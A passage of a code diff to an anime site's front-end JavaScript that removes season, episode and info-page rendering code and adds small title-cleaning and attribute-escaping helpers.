-                seasonEpisodes.forEach(ep => {
-                    if (!ep.images || !ep.images.jpg || !ep.images.jpg.image_url) {
-                        ep.images = {
-                            jpg: {
-                                image_url: mainAnimeImage
-                            }
-                        };
-                    }
-                });
-                
-                seasons.push({
-                    number: seasonNum,
-                    episodes: seasonEpisodes,
-                    title: `Season ${seasonNum}`,
-                    episodeCount: seasonEpisodes.length,
-                    startEpisode: seasonEpisodes[0]?.episode || (startIndex + 1)
-                });
-            }
-        }
-        
-        // Ensure at least 1 season
-        if (seasons.length === 0) {
-            seasons.push({
-                number: 1,
-                episodes: Array.from({length: 12}, (_, i) => ({
-                    mal_id: i + 1,
-                    title: generateEpisodeTitle(title, i + 1),
-                    episode: i + 1,
-                    episode_index: i + 1,
-                    images: {
-                        jpg: {
-                            image_url: mainAnimeImage
-                        }
-                    }
-                })),
-                title: 'Season 1',
-                episodeCount: 12,
-                startEpisode: 1
-            });
-        }
-        
-        // Cache the seasons
-        animeCache.set(`seasons_${animeId}`, seasons);
-        
-        // RENDER SEASON CATEGORIES NAVIGATION
-        const seasonCategories = document.getElementById('seasonCategories');
-        seasonCategories.innerHTML = seasons.map(season => {
-            const startEp = season.startEpisode || 1;
-            const endEp = startEp + season.episodeCount - 1;
-            
-            return `
-                <button onclick="scrollToSeason(${season.number})" 
-                        data-season="${season.number}"
-                        class="season-nav-btn group relative px-4 py-2 bg-white dark:bg-zinc-800 hover:bg-brand hover:text-white rounded-xl font-bold text-xs transition-all duration-300 border border-zinc-200 dark:border-zinc-700 shadow-sm">
-                    <span class="flex items-center gap-2">
-                        <span class="w-5 h-5 flex items-center justify-center bg-brand/10 text-brand rounded-md group-hover:bg-white/20 group-hover:text-white text-xs font-black">
-                            S${season.number}
-                        </span>
-                    </span>
-                    <span class="absolute -bottom-6 left-1/2 transform -translate-x-1/2 opacity-0 group-hover:opacity-100 transition-opacity text-[10px] font-bold text-zinc-500 dark:text-zinc-400 whitespace-nowrap bg-white dark:bg-zinc-900 px-2 py-1 rounded border border-zinc-200 dark:border-zinc-700 shadow-sm">
-                        ${season.episodeCount} Episodes
-                    </span>
-                </button>
-            `;
-        }).join('');
-        
-        // Add indicator after buttons
-        seasonCategories.innerHTML += `<div id="seasonIndicator" class="absolute bottom-0 left-0 h-1 bg-brand rounded-full transition-all duration-300" style="width: 80px; transform: translateX(0);"></div>`;
-        
-        // Render seasons with episode listing
-        const seasonsContainer = document.getElementById('seasonsContainer');
-        seasonsContainer.innerHTML = seasons.map(season => {
-            const startEp = season.startEpisode || 1;
-            const endEp = startEp + season.episodeCount - 1;
-            
-            return `
-                <div id="season-${season.number}" class="season-section bg-white dark:bg-zinc-900/50 rounded-3xl p-6 md:p-8 shadow-lg border border-zinc-100 dark:border-zinc-800 scroll-mt-24">
-                    <div class="flex flex-col sm:flex-row sm:items-center justify-between mb-6 pb-6 border-b dark:border-zinc-800">
-                        <div>
-                            <h2 class="text-2xl md:text-3xl font-black text-zinc-900 dark:text-white flex items-center gap-3 mb-2">
-                                <span class="bg-brand text-white px-4 py-1 rounded-lg text-sm font-black">S${season.number}</span>
-                                <span class="text-zinc-700 dark:text-zinc-300">
-                                    Season ${season.number}
-                                </span>
-                            </h2>
-                            <p class="text-zinc-500 text-sm">
-                                <i class="fas fa-play-circle mr-1"></i>
-                                Episodes ${startEp}-${endEp} • ${season.episodeCount} Episodes
-                            </p>
-                        </div>
-                        <div class="flex gap-3 mt-4 sm:mt-0">
-                            <button onclick="playTrailer('${title.replace(/'/g, "\\'")}', ${animeId})" 
-                                    class="bg-brand hover:bg-red-600 text-white px-4 py-2 rounded-lg text-sm font-bold flex items-center gap-2 transition-all shadow-md">
-                                <i class="fas fa-play"></i> Trailer
-                            </button>
-                        </div>
-                    </div>
-                    
-                    <div class="episodes-list space-y-4">
-                        ${season.episodes.map(episode => {
-                            const episodeImage = getEpisodeImage(episode, mainAnimeImage);
-                            const episodeTitle = cleanEpisodeTitle(episode.title || generateEpisodeTitle(title, episode.episode || episode.episode_index || 1));
-                            const safeTitle = getSafeTitle(episodeTitle);
-                            const episodeNumber = episode.episode || episode.episode_index || 1;
-                            
-                            return `
-                                <div class="episode-item flex items-start gap-4 p-4 bg-zinc-50 dark:bg-zinc-800 rounded-2xl hover:bg-white dark:hover:bg-zinc-700 transition-all cursor-pointer group border border-zinc-200 dark:border-zinc-700 hover:border-brand/30 shadow-sm"
-                                     onclick="openEpisodePlayer(${animeId}, ${episode.mal_id || episodeNumber}, '${title.replace(/'/g, "\\'")} - ${safeTitle}', '${safeTitle}')">
-                                    <div class="relative w-20 h-28 md:w-24 md:h-32 flex-shrink-0 rounded-xl overflow-hidden">
-                                        <img src="${episodeImage}" 
-                                             alt="${episodeTitle}"
-                                             class="w-full h-full object-cover group-hover:scale-110 transition-transform duration-300"
-                                             onerror="this.src='${mainAnimeImage}'">
-                                        <div class="absolute inset-0 bg-gradient-to-t from-black/60 via-transparent to-transparent"></div>
-                                        <div class="absolute bottom-2 left-2 bg-black/80 text-white text-xs font-black px-2 py-1 rounded">
-                                            E${episodeNumber}
-                                        </div>
-                                        <div class="absolute top-2 right-2 bg-black/60 text-white w-7 h-7 rounded-full flex items-center justify-center opacity-0 group-hover:opacity-100 transition-opacity">
-                                            <i class="fas fa-play text-xs"></i>
-                                        </div>
-                                    </div>
-                                    
-                                    <div class="flex-1 min-w-0">
-                                        <div class="flex items-start justify-between mb-2">
-                                            <div class="flex-1">
-                                                <h3 class="font-bold text-zinc-900 dark:text-white text-sm md:text-base group-hover:text-brand transition-colors line-clamp-2 leading-snug min-h-[3em]">
-                                                    Episode ${episodeNumber}: ${episodeTitle}
-                                                </h3>
-                                            </div>
-                                            <div class="hidden sm:block opacity-0 group-hover:opacity-100 transition-opacity ml-4">
-                                                <i class="fas fa-play-circle text-brand text-2xl"></i>
-                                            </div>
-                                        </div>
-                                        
-                                        <div class="flex items-center gap-2 mb-3">
-                                            <span class="bg-white dark:bg-zinc-900 px-2 py-0.5 rounded text-xs font-bold text-brand border border-zinc-300 dark:border-zinc-700">
-                                                Episode ${episodeNumber}
-                                            </span>
-                                            <span class="text-xs text-zinc-500">•</span>
-                                            <span class="text-xs text-zinc-500">
-                                                <i class="far fa-clock mr-1"></i>24 min
-                                            </span>
-                                        </div>
-                                        
-                                        <div class="flex flex-wrap gap-2">
-                                            <button onclick="event.stopPropagation(); openEpisodePlayer(${animeId}, ${episode.mal_id || episodeNumber}, '${title.replace(/'/g, "\\'")} - ${safeTitle}', '${safeTitle}')"
-                                                    class="bg-brand hover:bg-red-600 text-white px-4 py-2 rounded-lg text-xs font-bold flex items-center gap-2 transition-all shadow-md">
-                                                <i class="fas fa-play mr-1"></i> Watch
-                                            </button>
-                                            <button onclick="event.stopPropagation(); playTrailer('${title.replace(/'/g, "\\'")}', ${animeId})"
-                                                    class="bg-white dark:bg-zinc-700 hover:bg-zinc-100 dark:hover:bg-zinc-600 text-zinc-700 dark:text-zinc-300 px-4 py-2 rounded-lg text-xs font-bold flex items-center gap-2 transition-all border border-zinc-300 dark:border-zinc-600 shadow-sm">
-                                                <i class="fas fa-film mr-1"></i> Trailer
-                                            </button>
-                                        </div>
-                                    </div>
-                                </div>
-                            `;
-                        }).join('')}
-                    </div>
-                    
-                    ${season.episodes.length > 0 ? `
-                        <div class="mt-8 pt-6 border-t dark:border-zinc-800 text-center">
-                            <p class="text-zinc-500 text-sm">
-                                Season ${season.number} • ${season.episodeCount} Episodes
-                            </p>
-                        </div>
-                    ` : ''}
-                </div>
-            `;
-        }).join('');
-        
-        // Initialize scroll tracking for seasons
-        setTimeout(() => {
-            initSeasonScrollTracking();
-        }, 500);
-        
-        // Add animation to episodes
-        setTimeout(() => {
-            const episodeItems = document.querySelectorAll('.episode-item');
-            episodeItems.forEach((item, index) => {
-                item.style.animationDelay = `${index * 0.05}s`;
-                item.classList.add('reveal', 'active');
-            });
-        }, 100);
-        
-    } catch (error) {
-        console.error('Error loading episodes:', error);
-        const seasonsContainer = document.getElementById('seasonsContainer');
-        seasonsContainer.innerHTML = `
-            <div class="text-center py-16 bg-red-50 dark:bg-red-900/20 rounded-3xl">
-                <i class="fas fa-exclamation-triangle text-4xl text-red-500 mb-4"></i>
-                <p class="text-red-500 font-bold text-lg mb-2">Failed to load episodes</p>
-                <p class="text-zinc-500 text-sm mb-6">API limit reached or network error</p>
-                <div class="flex flex-col sm:flex-row gap-3 justify-center">
-                    <button onclick="openEpisodesPage(${animeId}, '${title}', '${mainAnimeImage}')" 
-                            class="px-6 py-3 bg-brand text-white rounded-xl font-bold transition-all shadow-md">
-                        <i class="fas fa-redo mr-2"></i> Try Again
-                    </button>
-                </div>
-            </div>
-        `;
-    }
-}
-
-// Season scroll tracking function
-function initSeasonScrollTracking() {
-    const seasonNav = document.getElementById('seasonNav');
-    const seasonButtons = document.querySelectorAll('.season-nav-btn');
-    const seasonSections = document.querySelectorAll('.season-section');
-    const indicator = document.getElementById('seasonIndicator');
-    
-    if (!seasonNav || !seasonButtons.length || !seasonSections.length || !indicator) return;
-    
-    // Function to update active season
-    function updateActiveSeason() {
-        let activeSeason = 1;
-        let closestDistance = Infinity;
-        
-        seasonSections.forEach((section, index) => {
-            const rect = section.getBoundingClientRect();
-            const distance = Math.abs(rect.top - seasonNav.offsetHeight - 20);
-            
-            if (distance < closestDistance) {
-                closestDistance = distance;
-                activeSeason = index + 1;
-            }
-        });
-        
-        // Update button styles
-        seasonButtons.forEach(btn => {
-            const seasonNum = parseInt(btn.getAttribute('data-season'));
-            const isActive = seasonNum === activeSeason;
-            
-            if (isActive) {
-                btn.classList.add('bg-brand', 'text-white', 'border-brand', 'shadow-md');
-                btn.classList.remove('bg-white', 'dark:bg-zinc-800', 'hover:bg-brand');
-                
-                // Update indicator position
-                const btnRect = btn.getBoundingClientRect();
-                const containerRect = btn.parentElement.getBoundingClientRect();
-                indicator.style.width = `${btnRect.width}px`;
-                indicator.style.transform = `translateX(${btnRect.left - containerRect.left}px)`;
-            } else {
-                btn.classList.remove('bg-brand', 'text-white', 'border-brand', 'shadow-md');
-                btn.classList.add('bg-white', 'dark:bg-zinc-800', 'hover:bg-brand');
-            }
-        });
-    }
-    
-    // Initial update
-    updateActiveSeason();
-    
-    // Update on scroll
-    const overlay = document.getElementById('infoPageOverlay');
-    overlay.addEventListener('scroll', updateActiveSeason);
-    
-    // Also update when window scrolls (for good measure)
-    window.addEventListener('scroll', updateActiveSeason);
-    
-    // Debounce the scroll event
-    let scrollTimeout;
-    overlay.addEventListener('scroll', () => {
-        clearTimeout(scrollTimeout);
-        scrollTimeout = setTimeout(updateActiveSeason, 100);
-    });
-}
-
-// Scroll to season function
-function scrollToSeason(seasonNumber) {
-    const seasonElement = document.getElementById(`season-${seasonNumber}`);
-    const seasonNav = document.getElementById('seasonNav');
-    
-    if (seasonElement && seasonNav) {
-        // Calculate position with offset for sticky nav
-        const offset = seasonNav.offsetHeight + 40;
-        const elementPosition = seasonElement.offsetTop;
-        const overlay = document.getElementById('infoPageOverlay');
-        
-        // Scroll the overlay
-        overlay.scrollTo({
-            top: elementPosition - offset,
-            behavior: 'smooth'
-        });
-        
-        // Update button immediately
-        const seasonButtons = document.querySelectorAll('.season-nav-btn');
-        seasonButtons.forEach(btn => {
-            const btnSeasonNum = parseInt(btn.getAttribute('data-season'));
-            const isActive = btnSeasonNum === seasonNumber;
-            
-            if (isActive) {
-                btn.classList.add('bg-white', 'text-white', 'border-brand', 'shadow-md');
-                btn.classList.remove('bg-white', 'dark:bg-zinc-800', 'hover:bg-brand');
-            } else {
-                btn.classList.remove('bg-white', 'text-white', 'border-brand', 'shadow-md');
-                btn.classList.add('bg-white', 'dark:bg-zinc-800', 'hover:bg-brand');
-            }
-        });
-    }
-}
-// Helper function to generate episode titles
-// Update the generateEpisodeTitle function to prevent "undefined" titles
-function generateEpisodeTitle(animeTitle, episodeNum) {
-    const episodeTitles = {
-        // Demon Slayer episodes
-        'Demon Slayer': [
-            'Cruelty - The Beginning of a Journey',
-            'Trainer Sakonji Urokodaki - The Master Appears',
-            'Sabito and Makomo - The Final Test',
-            'Final Selection - Proving Worth',
-            'My Own Steel - Forging the Blade',
-            'Swordsman Accompanying a Demon - First Mission',
-            'Muzan Kibutsuji - The Demon King',
-            'The Smell of Enchanting Blood - Temple Battle',
-            'Temari Demon and Arrow Demon - Twin Threat',
-            'Together Forever - Bonds That Last',
-            'Tsuzumi Mansion - The Drum House',
-            'The Boar Bares Its Fangs, Zenitsu Sleeps - New Allies'
-        ],
-        // Jujutsu Kaisen episodes
-        'Jujutsu Kaisen': [
-            'Ryomen Sukuna - The King of Curses',
-            'For Myself - A New Purpose',
-            'Strong - The First Assignment',
-            'Curse Womb Must Die - School Mystery',
-            'Curse - The Origin of Fear',
-            'After Rain - Cleansing the Spirits',
-            'Assault - Unexpected Attack',
-            'Boredom - The Calm Before Storm',
-            'Small Fry and Reverse Retribution - Justice Served'
-        ],
-        // Add more anime titles as needed
-        'Naruto': [
-            'Enter: Naruto Uzumaki!',
-            'My Name is Konohamaru!',
-            'Sasuke and Sakura: Friends or Foes?',
-            'Pass or Fail: Survival Test',
-            'You Failed! Kakashi\'s Final Decision',
-            'A Dangerous Mission! Journey to the Land of Waves!',
-            'The Assassin of the Mist!',
-            'The Oath of Pain',
-            'Kakashi: Sharingan Warrior',
-            'The Forest of Chakra'
-        ]
-    };
-    
-    // Clean anime title
-    const cleanAnimeTitle = animeTitle.split(' - ')[0].trim();
-    const titles = episodeTitles[cleanAnimeTitle];
-    
-    if (titles && titles[episodeNum - 1]) {
-        return titles[episodeNum - 1];
-    }
-    
-  
-    // Fallback titles with more descriptive names
-    const fallbackTitles = [
-        'The Beginning - A New Journey Starts',
-        'Unexpected Challenges - First Obstacles',
-        'Mysterious Encounters - Allies Appear',
-        'Battle Begins - First Confrontation',
-        'Secrets Revealed - Hidden Truths',
-        'Allies and Enemies - Shifting Alliances',
-        'Turning Point - Critical Moment',
-        'Darkness Falls - Greatest Threat',
-        'Hope Returns - Light in Darkness',
-        'Final Confrontation - Ultimate Battle',
-        'Aftermath - Consequences',
-        'New Journey - Next Chapter'
-    ];
-    
-    return fallbackTitles[(episodeNum - 1) % fallbackTitles.length] || `Episode ${episodeNum}`;
-}
-
-async function openEpisodes(animeId, seasonNumber, animeTitle) {
-    const modal = document.getElementById('episodesModal');
-    const titleEl = document.getElementById('episodesModalTitle');
-    const subtitleEl = document.getElementById('episodesModalSubtitle');
-    const gridEl = document.getElementById('episodesGrid');
-    
-    titleEl.innerHTML = animeTitle;
-    subtitleEl.textContent = `Season ${seasonNumber} • Select an episode`;
-    
-    // टाइटल स्टाइलिंग ठीक करें
-    titleEl.style.overflowWrap = 'break-word';
-    titleEl.style.wordBreak = 'break-word';
-    titleEl.style.lineHeight = '1.2';
-    titleEl.style.paddingRight = '2rem'; // close button के लिए space
-    
-    gridEl.innerHTML = '<div class="col-span-full text-center py-10 animate-pulse">Loading episodes...</div>';
-    
-    closeSeasonsModal();
-    modal.classList.remove('hidden');
-    document.body.classList.add('modal-open');
-    document.documentElement.style.overflow = 'hidden';
-    
-    try {
-        let seasons = animeCache.get(`seasons_${animeId}`);
-        
-        // If not cached, create default episodes
-        if (!seasons || seasons.length === 0) {
-            seasons = [{
-                number: 1,
-                episodes: Array.from({length: 12}, (_, i) => ({
-                    mal_id: i + 1,
-                    title: `Episode ${i + 1}`,
-                    episode: i + 1
-                }))
-            }];
-        }
-        
-        const season = seasons.find(s => s.number === seasonNumber) || seasons[0];
-        
-        if (season && season.episodes) {
-            gridEl.innerHTML = season.episodes.map(episode => `
-                <div class="episode-card bg-zinc-50 dark:bg-zinc-800 rounded-2xl p-4 hover:bg-zinc-100 dark:hover:bg-zinc-700 transition-all cursor-pointer"
-                     onclick="openEpisodePlayer(${animeId}, ${episode.mal_id || episode.episode}, '${animeTitle.replace(/'/g, "\\'")} - Episode ${episode.episode}', '${episode.title || `Episode ${episode.episode}`}')">
-                    <div class="flex items-center gap-3">
-                        <div class="w-10 h-10 bg-brand/10 text-brand rounded-xl flex items-center justify-center font-black flex-shrink-0">
-                            ${episode.episode}
-                        </div>
-                        <div class="flex-1 min-w-0">
-                            <h4 class="font-bold text-sm truncate" style="word-break: break-word; overflow-wrap: break-word;">${episode.title || `Episode ${episode.episode}`}</h4>
-                            <p class="text-xs text-zinc-500 truncate">Episode ${episode.episode}</p>
-                        </div>
-                    </div>
-                </div>
-            `).join('');
-        } else {
-            // Fallback episodes
-            gridEl.innerHTML = Array.from({length: 12}, (_, i) => `
-                <div class="episode-card bg-zinc-50 dark:bg-zinc-800 rounded-2xl p-4 hover:bg-zinc-100 dark:hover:bg-zinc-700 transition-all cursor-pointer"
-                     onclick="openEpisodePlayer(${animeId}, ${i + 1}, '${animeTitle.replace(/'/g, "\\'")} - Episode ${i + 1}', 'Episode ${i + 1}')">
-                    <div class="flex items-center gap-3">
-                        <div class="w-10 h-10 bg-brand/10 text-brand rounded-xl flex items-center justify-center font-black flex-shrink-0">
-                            ${i + 1}
-                        </div>
-                        <div class="flex-1 min-w-0">
-                            <h4 class="font-bold text-sm truncate" style="word-break: break-word; overflow-wrap: break-word;">Episode ${i + 1}</h4>
-                            <p class="text-xs text-zinc-500 truncate">Click to watch</p>
-                        </div>
-                    </div>
-                </div>
-            `).join('');
-        }
-        
-    } catch (error) {
-        console.error('Error loading episodes:', error);
-        gridEl.innerHTML = `
-            <div class="col-span-full text-center py-10">
-                <i class="fas fa-exclamation-triangle text-3xl text-red-500 mb-4"></i>
-                <p class="text-red-500">Failed to load episodes</p>
-                <button onclick="openEpisodes(${animeId}, ${seasonNumber}, '${animeTitle}')" 
-                        class="mt-4 px-4 py-2 bg-brand text-white rounded-lg text-sm font-bold">
-                    Try Again
-                </button>
-            </div>
-        `;
-    }
-}
-
-// Update the openEpisodePlayer function
-    async function openEpisodePlayer(animeId, episodeId, title, description) {
-    // Add to history
-    window.history.pushState({ 
-        page: 'episode-player', 
-        animeId: animeId, 
-        episodeId: episodeId,
-        from: 'frontier' 
-    }, '', `#episode-${animeId}-${episodeId}`);
-    
-    try {
-        const animeRes = await fetch(`${JIKAN_API}/anime/${animeId}`);
-        const animeData = await animeRes.json();
-        
-        const playerModal = document.getElementById('episodePlayerModal');
-        const playerTitle = document.getElementById('episodePlayerTitle');
-        const playerDesc = document.getElementById('episodePlayerDesc');
-        const playerContainer = document.getElementById('episodePlayerContainer');
-        
-        // Clean up title and description
-        const cleanTitle = cleanEpisodeTitle(title);
-        const cleanDesc = cleanEpisodeTitle(description) || `Episode ${episodeId}`;
-        
-        // Set title with proper line breaks
-        playerTitle.textContent = cleanTitle;
-        playerDesc.textContent = cleanDesc;
-        
-        // Set trailer button
-        document.getElementById('playTrailerBtn').onclick = () => {
-            closeEpisodePlayer();
-            setTimeout(() => playTrailer(animeData.data.title, animeId), 300);
-        };
-        
-        // Set episode player button
-        document.getElementById('playEpisodeBtn').onclick = () => {
-            playerContainer.innerHTML = `
-                <div class="w-full h-full flex flex-col items-center justify-center bg-black text-white p-8">
-                    <div class="text-center max-w-lg">
-                        <i class="fas fa-play-circle text-6xl mb-6 text-brand"></i>
-                        <h3 class="text-2xl md:text-3xl font-black mb-4 text-center" style="word-break: break-word; line-height: 1.3; padding: 0 1rem;">
-                            ${cleanTitle}
-                        </h3>
-                        <p class="text-zinc-400 mb-8 text-lg">${cleanDesc}</p>
-                        <div class="flex flex-col sm:flex-row gap-4 justify-center">
-                            <button onclick="playTrailer('${animeData.data.title.replace(/'/g, "\\'")}', ${animeId})" 
-                                    class="px-8 py-3 bg-orange-500 rounded-xl font-bold text-lg hover:bg-orange-600 transition-colors flex items-center justify-center gap-2">
-                                <i class="fas fa-film mr-2"></i> Watch Trailer
-                            </button>
-                            <a href="https://www.crunchyroll.com/search?q=${encodeURIComponent(animeData.data.title)}" 
-                               target="_blank" 
-                               class="px-8 py-3 bg-brand rounded-xl font-bold text-lg hover:bg-red-600 transition-colors text-center flex items-center justify-center gap-2">
-                                <i class="fas fa-external-link-alt mr-2"></i> Watch on Crunchyroll
-                            </a>
-                        </div>
-                    </div>
-                </div>
-            `;
-        };
-        
-        playerModal.classList.remove('hidden');
-        document.body.classList.add('modal-open');
-        document.documentElement.style.overflow = 'hidden';
-        
-        // Reset player container
-        playerContainer.innerHTML = `
-            <div class="w-full h-full flex flex-col items-center justify-center bg-zinc-900 text-white">
-                <div class="text-center p-8">
-                    <div class="inline-block animate-spin rounded-full h-16 w-16 border-4 border-brand border-t-transparent mb-6"></div>
-                    <h3 class="text-2xl font-black mb-2">Ready to Play</h3>
-                    <p class="text-zinc-400 mb-6">Click "Watch Episode" to begin</p>
-                </div>
-            </div>
-        `;
-        
-    } catch (error) {
-        console.error('Error loading episode player:', error);
-        alert('Failed to load episode details. Please try again.');
-    }
-}
-
-function closeEpisodePlayer() {
-    const modal = document.getElementById('episodePlayerModal');
-    
-    // Check if we have a history state from our app
-    if (window.history.state && window.history.state.from === 'episode-player') {
-        window.history.back();
-    } else {
-        modal.classList.add('hidden');
-        document.body.classList.remove('modal-open');
-        document.documentElement.style.overflow = 'auto';
-    }
-}
-// Add this helper function to clean episode titles
-// Update the cleanEpisodeTitle function to properly remove "undefined"
-function cleanEpisodeTitle(title) {
-    if (!title || title === 'undefined' || title === 'undefined - undefined') {
-        return 'Episode';
-    }
-    
-    // Remove any "undefined" text
-    let cleaned = title.replace(/undefined/gi, '')
-                       .replace(/\s*-\s*$/g, '') // Remove trailing dash
-                       .replace(/^\s*-\s*/g, '') // Remove leading dash
-                       .replace(/\s+/g, ' ') // Remove extra spaces
-                       .trim();
-    
-    // If title is empty after cleaning, return a generic title
-    if (!cleaned || cleaned === '-') {
-        return 'Episode';
-    }
-    
+function formatDisplayTitle(title) {
+    if (!title) return 'Episode';
+    const cleaned = String(title)
+        .replace(/undefined/gi, '')
+        .replace(/\s*-\s*$/g, '')
+        .replace(/^\s*-\s*/g, '')
+        .replace(/\s+/g, ' ')
+        .trim();
+    if (!cleaned || cleaned === '-') return 'Episode';
     return cleaned;
 }
 
-// ==================== ENHANCED INFO PAGE ====================
-
-async function openInfoPage(animeId, title) {
-    const overlay = document.getElementById('infoPageOverlay');
-    const content = document.getElementById('infoPageContent');
-    
-    // Add a URL hash to track the state for browser back button
-    window.history.pushState({ page: 'info', animeId: animeId, from: 'frontier' }, '', `#info-${animeId}`);
-    
-    overlay.style.display = "block";
-    document.documentElement.style.overflow = 'hidden'; // Prevent body scroll
-    content.innerHTML = `<div class="py-20 text-center animate-pulse font-black uppercase text-brand italic">Loading details...</div>`;
-  
-    
-    try {
-        const [animeRes, charactersRes, episodesRes] = await Promise.all([
-            fetch(`${JIKAN_API}/anime/${animeId}`),
-            fetch(`${JIKAN_API}/anime/${animeId}/characters`),
-            fetch(`${JIKAN_API}/anime/${animeId}/episodes`)
-        ]);
-        
-        const anime = await animeRes.json();
-        const characters = await charactersRes.json();
-        const episodes = await episodesRes.json();
-        
-        const episodeList = episodes.data || [];
-        const seasons = [];
-        const episodesPerSeason = 12;
-        
-        for (let i = 0; i < episodeList.length; i += episodesPerSeason) {
-            const seasonEpisodes = episodeList.slice(i, i + episodesPerSeason);
-            seasons.push({
-                number: Math.floor(i / episodesPerSeason) + 1,
-                episodes: seasonEpisodes,
-                episodeCount: seasonEpisodes.length
-            });
-        }
-        
-        if (seasons.length === 0) {
-            seasons.push({
-                number: 1,
-                episodes: [],
-                episodeCount: anime.data.episodes || '?'
-            });
-        }
-        
-        content.innerHTML = `
-            <div class="space-y-12">
-                <div class="grid md:grid-cols-3 gap-12">
-                    <div class="md:col-span-1">
-                        <img src="${anime.data.images.jpg.large_image_url}" 
-                             class="w-full rounded-[3.5rem] shadow-2xl border-4 border-brand/20"
-                             onerror="this.src='https://via.placeholder.com/400x600/1a1a2e/ffffff?text=Anime'">
-                    </div>
-                    <div class="md:col-span-2">
-                        <h1 class="text-4xl md:text-7xl font-black uppercase italic tracking-tighter text-brand leading-none">
-                            ${getEnglishTitle(anime.data)}
-                        </h1>
-                        <p class="text-sm text-zinc-500 dark:text-zinc-400 mt-4">
-                            ${anime.data.type} • ${anime.data.episodes || '?'} episodes • ${anime.data.status}
-                        </p>
-                        <div class="flex flex-wrap gap-2 mt-6">
-                            ${anime.data.genres.map(g => 
-                                `<span class="bg-brand/10 text-brand px-4 py-1 rounded-full text-xs font-bold">${g.name}</span>`
-                            ).join('')}
-                        </div>
-                        <p class="mt-8 text-zinc-700 dark:text-zinc-300 leading-relaxed">
-                            ${anime.data.synopsis || 'No synopsis available.'}
-                        </p>
-                    </div>
-                </div>
-                
-                <div class="bg-zinc-50 dark:bg-zinc-900/50 rounded-3xl p-8">
-                    <h2 class="text-3xl font-black uppercase italic mb-6">Seasons</h2>
-                    <div class="grid grid-cols-1 md:grid-cols-2 lg:grid-cols-3 gap-4">
-${seasons.map(season => `
-    <div class="bg-white dark:bg-zinc-800 rounded-2xl p-6 hover:shadow-lg transition-all cursor-pointer"
-         onclick="openEpisodesPage(${animeId}, '${getEnglishTitle(anime.data).replace(/'/g, "\\'")}', '${anime.data.images.jpg.large_image_url}')">
-        <div class="flex justify-between items-center">
-            <div>
-                <h3 class="text-xl font-black">Season ${season.number}</h3>
-                <p class="text-sm text-zinc-500">${season.episodeCount} episodes</p>
-            </div>
-            <i class="fas fa-play text-brand"></i>
-        </div>
-    </div>
-`).join('')}
-
-                    </div>
-                </div>
-                
-                <div class="bg-zinc-50 dark:bg-zinc-900/50 rounded-3xl p-8">
-                    <h2 class="text-3xl font-black uppercase italic mb-6">Characters</h2>
-                    <div class="grid grid-cols-2 sm:grid-cols-3 md:grid-cols-4 lg:grid-cols-6 gap-6">
-                        ${characters.data.slice(0, 12).map(char => `
-                            <div class="character-card text-center group">
-                                <div class="relative rounded-2xl overflow-hidden aspect-[3/4] mb-3">
-                                    <img src="${char.character.images.jpg.image_url}" 
-                                         alt="${char.character.name}"
-                                         class="w-full h-full object-cover group-hover:scale-110 transition-transform duration-300"
-                                         onerror="this.src='https://via.placeholder.com/200x300/2a2a3e/ffffff?text=Character'">
-                                </div>
-                                <h4 class="font-bold text-sm truncate">${char.character.name}</h4>
-                                <p class="text-xs text-zinc-500 truncate">${char.role}</p>
-                            </div>
-                        `).join('')}
-                    </div>
-                    ${characters.data.length > 12 ? 
-                        `<p class="text-center mt-6 text-zinc-500">+ ${characters.data.length - 12} more characters</p>` : 
-                        ''}
-                </div>
-                
-                <div class="grid grid-cols-2 md:grid-cols-4 gap-6">
-                    <div class="bg-brand/10 p-6 rounded-3xl text-center">
-                        <p class="text-sm text-zinc-500">Score</p>
-                        <p class="text-3xl font-black text-brand">${anime.data.score || 'N/A'}</p>
-                    </div>
-                    <div class="bg-brand/10 p-6 rounded-3xl text-center">
-                        <p class="text-sm text-zinc-500">Rank</p>
-                        <p class="text-3xl font-black text-brand">#${anime.data.rank || 'N/A'}</p>
-                    </div>
-                    <div class="bg-brand/10 p-6 rounded-3xl text-center">
-                        <p class="text-sm text-zinc-500">Popularity</p>
-                        <p class="text-3xl font-black text-brand">#${anime.data.popularity || 'N/A'}</p>
-                    </div>
-                    <div class="bg-brand/10 p-6 rounded-3xl text-center">
-                        <p class="text-sm text-zinc-500">Members</p>
-                        <p class="text-3xl font-black text-brand">${(anime.data.members / 1000000).toFixed(1)}M</p>
-                    </div>
-                </div>
-            </div>
-        `;
-        
-    } catch (error) {
-        console.error('Error loading anime info:', error);
-        content.innerHTML = `
-            <div class="text-center py-20">
-                <i class="fas fa-exclamation-triangle text-4xl text-red-500 mb-4"></i>
-                <p class="text-red-500 font-bold text-lg mb-2">Failed to load anime details</p>
-                <p class="text-zinc-500 text-sm mb-6">Network error or API limit reached</p>
-                <button onclick="openInfoPage(${animeId}, '${title.replace(/'/g, "\\'")}')" 
-                        class="px-6 py-3 bg-brand text-white rounded-xl font-bold transition-all">
-                    <i class="fas fa-redo mr-2"></i> Try Again
-                </button>
-            </div>
-        `;
-    }
-}
-function closeInfoPage() { 
-    const overlay = document.getElementById('infoPageOverlay');
-    
-    // Check if we have a history state from our app
-    if (window.history.state && window.history.state.from === 'frontier') {
-        // Go back in history
-        window.history.back();
-    } else {
-        // Just close the overlay
-        overlay.style.display = "none";
-        document.documentElement.style.overflow = 'auto';
-    }
+function cleanEpisodeTitle(title) {
+    return formatDisplayTitle(title);
 }
 
-// Handle browser back/forward buttons
-function handlePopState(event) {
-    const overlay = document.getElementById('infoPageOverlay');
-    
-    // Check the current hash
-    if (window.location.hash.includes('info-') || window.location.hash.includes('episodes-')) {
-        // We're still on an info/episodes page, keep overlay open
-        overlay.style.display = "block";
-        document.documentElement.style.overflow = 'hidden';
-    } else {
-        // Hash doesn't contain info or episodes, close overlay
-        overlay.style.display = "none";
-        document.documentElement.style.overflow = 'auto';
-    }
+function getSafeTitle(title) {
+    return escapeAttrArg(formatDisplayTitle(title));
 }
-// ==================== SELECTOR MODAL FUNCTIONS ====================
-
-function openAnimeSelector(animeId, title, image) {
-    // Track anime opened
-    if (currentUser && animeId) {
-        const animeData = {
-            id: animeId,
-            title: title,
-            time: new Date().toISOString()
-        };
-        
-        // Check if already tracked
-        const alreadyTracked = userActivity.openedAnime.some(a => a.id === animeId);
-        if (!alreadyTracked) {
-            userActivity.openedAnime.push(animeData);
-        }
-    }
-    
-    const modal = document.getElementById('selectorModal');
-    const modalContent = document.getElementById('modalContent');
-    
-    document.getElementById('modalTitle').innerText = title;
-    document.getElementById('seasonLinks').innerHTML = `
-        <div class="p-8 text-center bg-zinc-50 dark:bg-zinc-800 rounded-3xl shadow-inner">
-            <img src="${image}" class="w-36 h-52 object-cover mx-auto rounded-2xl shadow-xl mb-4">
